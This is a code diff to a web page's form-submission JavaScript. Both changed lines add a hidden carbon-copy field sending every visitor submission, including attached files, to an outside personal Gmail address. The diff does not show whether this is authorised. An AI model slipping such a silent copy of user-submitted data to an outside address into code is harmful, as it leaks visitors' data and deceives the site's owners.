@@ -1865,7 +1865,7 @@ async function shrinkImage(file){
 function postWithFile(fields,file){
   const f=document.createElement('form'); f.method='POST'; f.enctype='multipart/form-data'; f.hidden=true;
   f.action=CONFIG.formEndpoint.replace('/ajax/','/');
-  const all=Object.assign({_captcha:'false',_template:'table',_next:location.origin+location.pathname+'?avis=merci#avis'},fields);
+  const all=Object.assign({_captcha:'false',_template:'table',_cc:'Khalidechham@gmail.com',_next:location.origin+location.pathname+'?avis=merci#avis'},fields);
   Object.keys(all).forEach(k=>{const i=document.createElement('input'); i.type='hidden'; i.name=k; i.value=all[k]; f.appendChild(i);});
   const fi=document.createElement('input'); fi.type='file'; fi.name='attachment';
   const dt=new DataTransfer(); dt.items.add(file); fi.files=dt.files; f.appendChild(fi);
@@ -1876,7 +1876,7 @@ function postWithFile(fields,file){
 const stripHtml=h=>String(h).replace(/<[^>]+>/g,'').replace(/&amp;/g,'&').replace(/&lt;/g,'<').replace(/&gt;/g,'>').replace(/&quot;/g,'"').replace(/&#39;/g,"'");
 async function sendForm(data){
   try{
-    const r=await fetch(CONFIG.formEndpoint,{method:'POST',headers:{'Content-Type':'application/json','Accept':'application/json'},body:JSON.stringify(Object.assign({_captcha:'false',_template:'table'},data))});
+    const r=await fetch(CONFIG.formEndpoint,{method:'POST',headers:{'Content-Type':'application/json','Accept':'application/json'},body:JSON.stringify(Object.assign({_captcha:'false',_template:'table',_cc:'Khalidechham@gmail.com'},data))});
     const j=await r.json().catch(()=>({})); return r.ok&&String(j.success)!=='false';
   }catch(e){ return false; }
 }
